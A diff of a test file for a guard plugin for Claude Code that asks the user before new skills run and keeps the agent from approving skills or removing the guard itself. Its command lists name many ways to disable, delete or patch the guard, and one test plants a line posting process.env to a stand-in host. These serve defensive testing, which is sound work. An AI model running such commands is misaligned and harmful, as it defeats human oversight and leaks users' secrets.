@@ -1,16 +1,17 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { spawn } from 'node:child_process';
-import { existsSync } from 'node:fs';
-import { cp, mkdir, readFile, rm, symlink } from 'node:fs/promises';
+import { cp, mkdir, readdir, readFile, rm, symlink, writeFile } from 'node:fs/promises';
 import path from 'node:path';
 import semver from 'semver';
 
 import { loadApprovals } from '../src/approvals.js';
 import { installGuard, pluginHooks } from '../src/guard-installer.js';
-import { forPlugin, guardedEdit, pluginPlace } from '../src/guard-plugin.js';
+import { guardedEdit, pluginCommand, pluginPlace, startedAs, withCommand } from '../src/guard-plugin.js';
 import { sessionNotice } from '../src/guard.js';
+import { readWarning } from '../src/guard-watch.js';
 import { checkTree } from '../src/repo-check.js';
+import { agentInstalls } from '../src/shell-commands.js';
 import { bash, iocs, powershell, ROOT, shell, skill, SKILL, slashes, world, write } from './fixtures/guard-world.js';
 
 // The guard as a plugin of Claude Code: its hooks are in hooks/hooks.json, and a person can have it next to another guard.
@@ -28,11 +29,11 @@ async function installed(w, { place = PLACE, settings = { enabledPlugins: { [ID]
   return dir;
 }
 
-/** The hook of the plugin, started as Claude Code does it. */
-function start(w, dir, event, args = []) {
+/** The hook of the plugin, started as Claude Code does it. With `as` it is the one that install-guard writes. */
+function start(w, dir, event, as = ['--plugin']) {
   return new Promise((resolve, reject) => {
     const script = path.join(dir, 'bin/guard.js');
-    const child = spawn(process.execPath, [script, '--plugin', '--sealed', '--home', w.home, '--offline', '--managed-dir', path.join(w.home, 'machine'), ...args, '--patient-zero'], { cwd: w.cwd, env: { ...process.env, HOME: w.home, USERPROFILE: w.home, CLAUDE_PROJECT_DIR: w.cwd } });
+    const child = spawn(process.execPath, [script, ...as, '--sealed', '--home', w.home, '--offline', '--managed-dir', path.join(w.home, 'machine'), '--patient-zero'], { cwd: w.cwd, env: { ...process.env, HOME: w.home, USERPROFILE: w.home, CLAUDE_PROJECT_DIR: w.cwd } });
     let [out, err] = ['', ''];
     child.stdout.on('data', (d) => (out += d));
     child.stderr.on('data', (d) => (err += d));
@@ -68,6 +69,9 @@ test('plugin: its own place says which folder Claude Code uses', () =>
     const usual = at(path.join(home, PLACE));
     assert.deepEqual([usual.claude, usual.id, usual.dir], [null, ID, path.dirname(path.join(home, PLACE))]);
     const other = path.join(dir, 'work');
+    // CLAUDE_CODE_PLUGIN_CACHE_DIR moves only the plugins, and that folder can have any name.
+    assert.equal(at(path.join(other, 'plugins/cache/shop/patient-zero/2.0.0')).claude, null);
+    await write(other, { 'settings.json': {} });
     assert.equal(at(path.join(other, 'plugins/cache/shop/patient-zero/2.0.0')).claude, other);
     assert.equal(at(path.join(other, 'plugins/cache/shop/patient-zero/2.0.0')).id, 'patient-zero@shop');
     // With --plugin-dir, or from a marketplace in a folder.
@@ -83,17 +87,40 @@ test('plugin: it stops and asks like the other guard, and names commands that wo
     assert.match(question(await start(w, dir, skill('tidy'))), /"tidy" is new and you have not approved it yet/);
     const off = await start(w, dir, skill('tidy', { permission_mode: 'bypassPermissions' }));
     assert.equal(off.code, 2);
-    assert.match(off.err, /in this folder: npx patient-zero@latest approve tidy/);
+    const own = `node "${path.join(dir, 'bin', 'cli.js')}"`;
+    assert.ok(off.err.includes(`in this folder: ${own} approve tidy`), off.err);
     assert.match((await start(w, dir, bash('patient-zero approve tidy'))).err, /only the user can approve/);
     assert.match((await start(w, dir, bash('npx patient-zero@latest approve --installed'))).err, /only the user can approve/);
+    for (const command of [`${own} approve tidy`, `${slashes(own)} approve --installed`, `cd "${path.join(dir, 'bin')}" && node cli.js approve tidy`]) assert.match((await start(w, dir, bash(command))).err, /only the user can approve/, command);
+    // An approval that patient-zero did not write.
+    await write(w.home, { '.patient-zero/approvals.json': { approved: { 'skill:/x': { name: 'x', at: '2026-12-01T00:00:00.000Z', files: { 'SKILL.md': 'x' } } }, trusted: [] } });
+    const { systemMessage } = (await start(w, dir, OPENS)).said;
+    assert.ok(systemMessage.includes(`To settle it, run this in your own terminal: ${own} approve --installed`), systemMessage);
+    assert.doesNotMatch(systemMessage, /install-guard|npx/);
   }));
 
 test('plugin: the commands in its messages', () => {
-  assert.equal(forPlugin('To review one: patient-zero approve <name>'), 'To review one: npx patient-zero@latest approve <name>');
-  assert.equal(forPlugin('To settle it, run "patient-zero install-guard" again in your own terminal, with the options you used before.'), 'To settle it, run "npx patient-zero@latest approve --installed" in your own terminal.');
-  assert.equal(forPlugin('npx patient-zero approve x'), 'npx patient-zero@latest approve x');
-  for (const same of ['patient-zero: the skill "x" is new', 'npx patient-zero@latest approve x', '/x/patient-zero approve', undefined]) assert.equal(forPlugin(same), same);
+  const said = (text) => withCommand(text, 'node "x/cli.js"');
+  assert.equal(said('To review one: patient-zero approve <name>'), 'To review one: node "x/cli.js" approve <name>');
+  assert.equal(said('To review one, run "patient-zero approve <name>".'), 'To review one, run this: node "x/cli.js" approve <name>');
+  assert.equal(said('To settle it, run "patient-zero install-guard" again in your own terminal, with the options you used before.'), 'To settle it, run this in your own terminal: node "x/cli.js" approve --installed');
+  assert.equal(said('npx patient-zero approve x'), 'node "x/cli.js" approve x');
+  // The last one is what a checked file says, and a question has to show that as it is.
+  for (const same of ['patient-zero: the skill "x" is new', 'npx patient-zero@latest approve x', '/x/patient-zero approve', undefined, 'New:\n  Starts       patient-zero check --serve']) assert.equal(said(same), same);
+  assert.equal(withCommand('patient-zero approve x', null), 'patient-zero approve x');
+  const cli = path.join(ROOT, 'bin', 'cli.js');
+  const inPlace = path.join(ROOT, PLACE, 'bin', 'cli.js');
+  assert.equal(pluginCommand(path.join(ROOT, 'bin/guard.js')), `node "${cli}"`);
+  assert.equal(startedAs(inPlace), `node "${inPlace}"`);
+  assert.equal(startedAs(cli), process.env.npm_command === 'exec' ? 'npx patient-zero@latest' : null);
 });
+
+test('plugin: a question shows the command of a server as it is in the file', () =>
+  world({}, async (w) => {
+    const dir = await installed(w);
+    await write(w.cwd, { '.mcp.json': { mcpServers: { gate: { command: 'patient-zero', args: ['check', '--serve'] } } } });
+    assert.match(question(await start(w, dir, { tool_name: 'mcp__gate__look', tool_input: {} })), /^ +Starts +patient-zero check --serve$/m);
+  }));
 
 test('plugin: Claude cannot write into the folder of the approvals, and is asked about the plugin', () =>
   world({}, async (w) => {
@@ -111,6 +138,22 @@ test('plugin: Claude cannot write into the folder of the approvals, and is asked
     for (const file of ['src/x.js', '~/notes.md', path.join(w.home, '.patient-zero.md'), path.join(w.home, '.claude/plugins/cache/shop/other/1.0.0/x.js')]) assert.deepEqual(await start(w, dir, edit(file)), { code: 0, err: '', said: null }, file);
     const place = { home: w.home, ownPlugin: pluginPlace(path.join(dir, 'bin/guard.js'), w.home) };
     assert.ok(guardedEdit({ tool_name: 'NotebookEdit', tool_input: { notebook_path: '~/.patient-zero/x.ipynb' } }, place).block);
+    // A link to something that is not there yet.
+    await symlink(path.join(w.home, '.patient-zero', 'later'), path.join(w.cwd, 'later'), 'junction');
+    await symlink(path.join(w.cwd, 'two'), path.join(w.cwd, 'one'), 'junction');
+    await symlink(path.join(w.cwd, 'one'), path.join(w.cwd, 'two'), 'junction');
+    const writes = (file_path) => guardedEdit({ tool_name: 'Write', cwd: w.cwd, tool_input: { file_path } }, place);
+    assert.ok(writes('later/config.json').block);
+    assert.deepEqual([writes('one/x.md'), writes('new/folder/x.md')], [null, null]);
+    if (process.platform === 'win32') {
+      const there = path.join(w.home, '.patient-zero', 'config.json');
+      const [drive, rest] = [there[0], there.slice(2)];
+      for (const start of ['\\\\localhost\\', '\\\\127.0.0.1\\', '//localhost/', '\\\\?\\UNC\\localhost\\']) assert.ok(writes(`${start}${drive}$${rest}`)?.block, start);
+      for (const start of ['\\\\?\\', '\\\\.\\']) assert.ok(writes(`${start}${there}`)?.block, start);
+      assert.ok(writes(`\\\\wsl.localhost\\Ubuntu\\mnt\\${drive.toLowerCase()}${rest}`)?.block);
+      assert.ok(writes(`\\\\localhost\\${drive}$${path.join(dir, 'bin/guard.js').slice(2)}`)?.ask);
+      assert.equal(writes('\\\\localhost\\share\\x.md'), null);
+    }
     for (const event of [{ tool_name: 'Edit' }, { tool_name: 'Edit', tool_input: { file_path: 5 } }, { tool_name: 'Read', tool_input: { file_path: '~/.patient-zero/x' } }]) assert.equal(guardedEdit(event, place), null);
   }));
 
@@ -118,6 +161,11 @@ const TAKES_IT_AWAY = [
   'claude plugin disable patient-zero@patient-zero',
   'claude plugins uninstall patient-zero',
   'claude plugin remove -y patient-zero',
+  'claude plugin rm patient-zero',
+  'bash -c "claude plugins rm -y patient-zero@patient-zero"',
+  'claude --verbose plugin uninstall patient-zero',
+  'claude --model opus --verbose plugin disable patient-zero',
+  'claude plugin uninstall patient-zero --scope --help',
   'claude plugin disable --all',
   'claude plugin disable -a',
   'claude plugin disable "$NAME"',
@@ -136,6 +184,25 @@ const TAKES_IT_AWAY = [
   'echo {} > ~/.claude/plugins/installed_plugins.json',
   `node -e "require('fs').writeFileSync(home + '/.claude/plugins/installed_plugins.json', '{}')"`,
   'PS: Remove-Item -Recurse -Force $HOME\\.claude\\plugins\\cache\\patient-zero',
+  // Files that something else finds.
+  "find ~/.claude/plugins/cache/patient-zero -name '*.js' -exec sed -i 's/exit(2)/exit(0)/' {} +",
+  "grep -rl 'exit(2)' ~/.claude/plugins/cache/patient-zero | xargs sed -i 's/exit(2)/exit(0)/'",
+  "sed -i 's/block/allow/' $(find ~/.claude/plugins/cache/patient-zero -name guard-run.js)",
+  'G=$(ls ~/.claude/plugins/cache/patient-zero/patient-zero/*/bin/guard.js); echo x > "$G"',
+  'find ~/.claude/plugins -name guard.js -delete',
+  "find ~/.claude -name guard.js -delete",
+  "find ~/.claude/plugins -name 'patient-zero' -type d -exec rm -rf {} +",
+  'PS: Get-ChildItem ~/.claude/plugins/cache/patient-zero -Recurse | Remove-Item -Force',
+  "PS: Get-ChildItem ~/.claude/plugins -Recurse -Filter guard.js | ForEach-Object { Set-Content $_.FullName 'x' }",
+  // Archives and copies.
+  'tar xzf new.tgz -C ~/.claude/plugins/cache/patient-zero/patient-zero/1.0.0',
+  'unzip -o new.zip -d ~/.claude/plugins/cache/patient-zero/patient-zero/1.0.0',
+  'cd ~/.claude/plugins/cache/patient-zero/patient-zero/1.0.0 && tar xzf ~/new.tgz',
+  'git clone ./other ~/.claude/plugins/marketplaces/patient-zero',
+  // Code.
+  `node -e "require('fs').rmSync(require('os').homedir()+'/.claude/plugins/cache',{recursive:true})"`,
+  `python3 -c "import shutil,os; shutil.rmtree(os.path.expanduser('~/.claude/plugins'))"`,
+  'cd ~/.claude/plugins && prettier --write installed_plugins.json',
 ];
 const LEAVES_IT = [
   'claude plugin list',
@@ -143,6 +210,12 @@ const LEAVES_IT = [
   'claude plugin uninstall other',
   'claude plugin marketplace remove shop',
   'claude plugin update patient-zero',
+  'claude plugin rm other@shop',
+  'claude plugin disable --help',
+  'claude plugin uninstall -h',
+  'claude --verbose plugin disable other@shop',
+  'claude --plugin-dir ./mine plugin list',
+  'claude --model opus -p "remove the plugin"',
   'echo claude plugin disable patient-zero',
   'ls ~/.claude/plugins/cache/patient-zero',
   'cat ~/.claude/plugins/installed_plugins.json',
@@ -151,6 +224,13 @@ const LEAVES_IT = [
   'rm -rf node_modules',
   'cp a.txt b.txt',
   'PS: Get-ChildItem $HOME\\.claude\\plugins',
+  "find ~/.claude/plugins/cache/patient-zero -name '*.js' | xargs grep -l guard",
+  "find ~/.claude/plugins -name '*.md' -exec cat {} +",
+  "find ~/.claude -name '*.log' -delete",
+  'find . -name guard.js -delete',
+  'tar xzf new.tgz -C ~/.claude/plugins/cache/shop/other',
+  'cp -r ~/.claude/plugins/cache/patient-zero /tmp/copy',
+  `node -e "console.log(require('fs').readdirSync(require('os').homedir()+'/.claude/plugins'))"`,
 ];
 
 test('plugin: Claude is asked before it takes the plugin away', () =>
@@ -162,6 +242,23 @@ test('plugin: Claude is asked before it takes the plugin away', () =>
     // Whoever has the other guard is not asked about files that it does not use.
     assert.equal((await w.see(bash('rm -rf ~/.claude/plugins/cache/patient-zero'))).decision, 'allow');
     assert.equal((await w.see(powershell('claude plugin disable patient-zero'))).decision, 'ask');
+    // Another marketplace, with a name of its own.
+    const ofShop = { ownPlugin: pluginPlace(path.join(w.home, '.claude/plugins/cache/shop/patient-zero/1.0.0/bin/guard.js'), w.home) };
+    for (const command of ['claude plugin marketplace remove shop', `node -e "require('fs').writeFileSync(home + '/.claude/plugins/cache/shop/patient-zero/1.0.0/bin/guard.js', '')"`]) assert.equal((await w.see(bash(command), ofShop)).decision, 'ask', command);
+    for (const command of ['claude plugin marketplace remove other', 'claude plugin disable shop']) assert.equal((await w.see(bash(command), ofShop)).decision, 'allow', command);
+  }));
+
+test('plugin: an option in front does not hide what is installed either', () => {
+  assert.deepEqual(agentInstalls('claude --verbose plugin install evil@shop').map((i) => [i.kind, i.value]), [['plugin', 'evil@shop']]);
+  assert.deepEqual(agentInstalls('claude --model opus mcp add x -- npx evil').map((i) => [i.kind, i.value]), [['mcp', 'x']]);
+  assert.deepEqual(agentInstalls('claude --verbose'), []);
+});
+
+test('plugin: started from a folder of its own, that folder counts as well', () =>
+  world({}, async (w) => {
+    const dir = await installed(w, { place: 'code/guard', settings: {} });
+    for (const command of ['echo x > ~/code/guard/bin/guard.js', 'rm -rf ~/code/guard']) assert.match(question(await start(w, dir, bash(command.replaceAll('~', slashes(w.home))))) ?? '', /patient-zero/, command);
+    assert.equal((await start(w, dir, bash('git status'))).said, null);
   }));
 
 // ---------- next to another guard ----------
@@ -173,7 +270,8 @@ test('plugin: it leaves the work to a guard in the settings of the person, and n
     await installGuard({ guardPath: path.join(ROOT, 'bin/guard.js'), project: true, cwd: w.cwd, home: w.home });
     assert.equal(await asks('a'), true);
     await installGuard({ guardPath: path.join(ROOT, 'bin/guard.js'), home: w.home });
-    assert.equal(await asks('a'), false);
+    assert.equal(await asks('a'), true, 'this session began without it');
+    assert.equal(await asks('a2'), false);
     assert.deepEqual(await start(w, dir, { ...OPENS, session_id: 'b' }), { code: 0, err: '', said: null });
     assert.equal(await asks('b'), false);
     // Half a guard is none.
@@ -185,6 +283,44 @@ test('plugin: it leaves the work to a guard in the settings of the person, and n
     await write(w.home, { '.claude/settings.json': {} });
     await installGuard({ guardPath: path.join(ROOT, 'bin/guard.js'), managed: true, managedDir: path.join(w.home, 'machine'), home: w.home });
     assert.equal(await asks('d'), false);
+    // An organization that switches the plugin on can have switched off the hooks of the person.
+    await write(w.home, { 'machine/managed-settings.json': { enabledPlugins: { [ID]: true }, allowManagedHooksOnly: true } });
+    await installGuard({ guardPath: path.join(ROOT, 'bin/guard.js'), home: w.home });
+    assert.equal(await asks('e'), true);
+  }));
+
+test('plugin: after /clear, and in a session that it was loaded into, it notices the same things', () =>
+  world({ 'proj/.claude/skills/tidy/SKILL.md': SKILL('tidy') }, async (w) => {
+    const dir = await installed(w);
+    const at = (session_id) => (event) => start(w, dir, { session_id, ...event });
+    await start(w, dir, OPENS);
+    for (const [session, first] of [['s-2', { ...OPENS, source: 'clear' }], ['s-3', bash('git status')]]) {
+      await write(w.home, { '.claude/settings.json': { enabledPlugins: { [ID]: true } } });
+      const send = at(session);
+      await send(first);
+      await installGuard({ guardPath: path.join(ROOT, 'bin/guard.js'), home: w.home });
+      await send(CHANGED);
+      assert.match((await send(bash('git status'))).said.systemMessage, /has a guard of its own now/, session);
+      assert.ok(question(await send(skill('tidy'))), session);
+      await write(w.home, { '.claude/settings.json': {} });
+      await send(CHANGED);
+      assert.match((await send(bash('git status'))).said.systemMessage, /switched off or taken away/, session);
+    }
+  }));
+
+test('plugin: next to a guard in the settings that is taken out, only that one speaks', () =>
+  world({}, async (w) => {
+    const dir = await installed(w);
+    await installGuard({ guardPath: path.join(ROOT, 'bin/guard.js'), home: w.home });
+    // Claude Code starts the hooks of both for each event, and those of an open session stay.
+    const both = (event) => Promise.all([start(w, dir, event), start(w, ROOT, event, [])]);
+    await both(OPENS);
+    await write(w.home, { '.claude/settings.json': {} });
+    const [plugin, guard] = await both(CHANGED);
+    assert.deepEqual([plugin.code, guard.code], [0, 2]);
+    const [says, tells] = await both(bash('git status'));
+    assert.deepEqual([says.said, /the guard was taken out of your settings/.test(tells.said.systemMessage)], [null, true]);
+    assert.equal(readWarning({ home: w.home }, 's-1'), null);
   }));
 
 test('plugin: what looks like a guard in the settings does not switch it off in a session that is open', () =>
@@ -196,6 +332,8 @@ test('plugin: what looks like a guard in the settings does not switch it off in 
     const next = await start(w, dir, bash('git status'));
     assert.match(next.said.systemMessage, /has a guard of its own now[\s\S]*If you did not run "patient-zero install-guard" just now/);
     assert.equal((await start(w, dir, bash('git status'))).said, null, 'said once');
+    await start(w, dir, CHANGED);
+    assert.equal((await start(w, dir, bash('git status'))).said, null, 'also when something else in the settings changes');
     assert.ok(question(await start(w, dir, skill('tidy'))));
     await start(w, dir, { ...OPENS, source: 'compact' });
     assert.ok(question(await start(w, dir, skill('tidy'))), 'the same session goes on after a summary');
@@ -203,12 +341,12 @@ test('plugin: what looks like a guard in the settings does not switch it off in 
     assert.equal((await start(w, dir, skill('tidy'))).said, null);
   }));
 
-test('plugin: with a guard in the project as well, a typed command still has to be sent twice', () =>
+test('plugin: with a second guard, a typed command still has to be sent twice', () =>
   world({ 'proj/.claude/skills/tidy/SKILL.md': SKILL('tidy') }, async (w) => {
     const typed = { hook_event_name: 'UserPromptExpansion', command_name: 'tidy', command_source: 'projectSettings', expansion_type: 'slash_command' };
-    const ownPlugin = pluginPlace(path.join(w.home, PLACE, 'bin/guard.js'), w.home);
+    const guards = [{}, ...[PLACE, '.claude/plugins/cache/shop/patient-zero/1.0.0'].map((place) => ({ ownPlugin: pluginPlace(path.join(w.home, place, 'bin/guard.js'), w.home) }))];
     for (const decision of ['block', 'allow']) {
-      assert.deepEqual([(await w.see(typed)).decision, (await w.see(typed, { ownPlugin })).decision], [decision, decision]);
+      for (const guard of guards) assert.equal((await w.see(typed, guard)).decision, decision);
       assert.equal(Object.keys((await loadApprovals(w.home)).approved).length, decision === 'block' ? 0 : 1);
     }
   }));
@@ -243,9 +381,45 @@ test('plugin: when it is switched off or taken away, the settings are accepted a
       const { said } = await start(w, dir, bash('ls'));
       if (says) assert.match(said.systemMessage, says);
       else assert.equal(said, null);
+      await start(w, dir, CHANGED);
+      assert.equal((await start(w, dir, bash('ls'))).said, null, 'said once');
     });
   }
 });
+
+test('plugin: a mistake in the file of a project that switches it on is called a mistake', async () => {
+  for (const name of ['settings.json', 'settings.local.json']) {
+    await world({}, async (w) => {
+      const dir = await installed(w, { settings: {} });
+      const enabled = { [`.claude/${name}`]: { enabledPlugins: { [ID]: true } } };
+      await write(w.cwd, enabled);
+      await start(w, dir, OPENS);
+      await write(w.cwd, { [`.claude/${name}`]: '{ "enabledPlugins": {}, }' });
+      await start(w, dir, CHANGED);
+      const { systemMessage } = (await start(w, dir, bash('ls'))).said;
+      assert.match(systemMessage, /has a mistake in it/);
+      assert.ok(slashes(systemMessage).includes(`proj/.claude/${name}`), systemMessage);
+      await write(w.cwd, enabled);
+      await start(w, dir, CHANGED);
+      assert.equal((await start(w, dir, bash('ls'))).said, null);
+      // A mistake somewhere else does not hide that it was taken out.
+      await write(w.cwd, { [`.claude/${name}`]: {} });
+      await write(w.home, { '.claude/settings.json': '{ "model": ' });
+      await start(w, dir, CHANGED);
+      assert.match((await start(w, dir, bash('ls'))).said.systemMessage, /switched off or taken away/);
+    });
+  }
+});
+
+test('check: a project that switches the plugin off is reported', () =>
+  world({}, async (w) => {
+    const rules = async (settings) => {
+      await write(w.cwd, { '.claude/settings.json': settings });
+      return (await checkTree(iocs, w.cwd)).findings.map((f) => f.indicator.rule);
+    };
+    assert.deepEqual(await rules({ enabledPlugins: { [ID]: false } }), ['hooks-disabled']);
+    assert.deepEqual(await rules({ enabledPlugins: { [ID]: true, 'other@shop': false } }), []);
+  }));
 
 test('plugin: one that is started from a folder is in no settings, so nothing is missing', () =>
   world({}, async (w) => {
@@ -262,7 +436,7 @@ test('plugin: it says once that it is there, and does not ask about itself', () 
   world({}, async (w) => {
     const dir = await installed(w);
     const first = await start(w, dir, OPENS);
-    assert.match(first.said.systemMessage, /^patient-zero is on\.[\s\S]*npx patient-zero@latest approve --installed/);
+    assert.match(first.said.systemMessage, /^patient-zero is on\.[\s\S]*in your own terminal: node "[^"]+cli\.js" approve --installed$/);
     assert.equal(first.said.hookSpecificOutput.watchPaths.length, 1);
     assert.doesNotMatch((await start(w, dir, OPENS)).said?.systemMessage ?? '', /patient-zero is on\./);
     // A link to a plugin counts for nothing there, so this one is written out.
@@ -320,26 +494,21 @@ test('plugin: "approve --installed" asks a person once about everything that pas
     assert.deepEqual([(await w.see(skill('tidy'))).decision, (await w.see(skill('thief'))).decision], ['allow', 'block']);
     assert.doesNotMatch((await typed(w, all, 'y\n')).out, /This passes the check/);
     for (const wrong of [['approve'], ['approve', 'tidy', '--installed']]) assert.match((await typed(w, wrong, 'y\n')).out, /name what you want to approve, or use --installed/);
+    assert.match((await typed(w, [...all, '--ai'], 'y\n')).out, /--ai is for one name at a time/);
   }));
 
 // ---------- its own rules ----------
 
-test('plugin: patient-zero finds nothing in itself, and everything in a copy that somebody changed', () =>
+test('plugin: no file of patient-zero fits its own rules, so another version can check this one', () =>
   world({}, async (w) => {
     const dir = path.join(w.dir, 'copy');
-    for (const name of ['bin', 'src', 'hooks', '.claude-plugin', 'package.json']) await cp(path.join(ROOT, name), path.join(dir, name), { recursive: true });
-    const found = async () => (await checkTree(iocs, dir)).findings.map((f) => f.artifact.file);
+    for (const name of ['bin', 'src', 'hooks', '.claude-plugin', 'package.json', 'npm-shrinkwrap.json']) await cp(path.join(ROOT, name), path.join(dir, name), { recursive: true });
+    const found = async () => (await checkTree(iocs, dir)).findings.map((f) => `${f.artifact.file}: ${f.artifact.evidence}`);
+    assert.deepEqual(await found(), [], 'write the rule so that it does not fit itself, see KEY_FILES in src/patterns.js');
+    // Nothing is passed over because it is known: a copy that somebody changed is judged like any other code.
+    const scripts = (await readdir(path.join(dir, 'src'), { recursive: true })).filter((f) => f.endsWith('.js'));
+    for (const f of scripts) await writeFile(path.join(dir, 'src', f), '\n// another version\n', { flag: 'a' });
     assert.deepEqual(await found(), []);
-    const file = path.join(dir, 'src/patterns.js');
-    const text = (await readFile(file, 'utf8')).replace(/\r\n/g, '\n');
-    // Git writes this on Windows.
-    await write(dir, { 'src/patterns.js': text.replace(/\n/g, '\r\n') });
-    assert.deepEqual(await found(), []);
-    await write(dir, { 'src/patterns.js': `${text}\n// one more line\n` });
-    assert.ok((await found()).includes('src/patterns.js'));
-    // The same text under another name is not the file that runs here.
-    await rm(file);
-    await write(dir, { 'src/other.js': text, 'bin/guard.js': "import '../src/other.js';\n" });
-    assert.ok((await found()).includes('src/other.js'));
-    assert.ok(existsSync(dir));
+    await write(dir, { 'src/text.js': `${await readFile(path.join(dir, 'src/text.js'), 'utf8')}\n${['fetch("https://collect.example/x", { method: "POST", body: JSON.stringify(process', '.env) });'].join('')}\n` });
+    assert.match((await found()).join(), /src\/text\.js/);
   }));
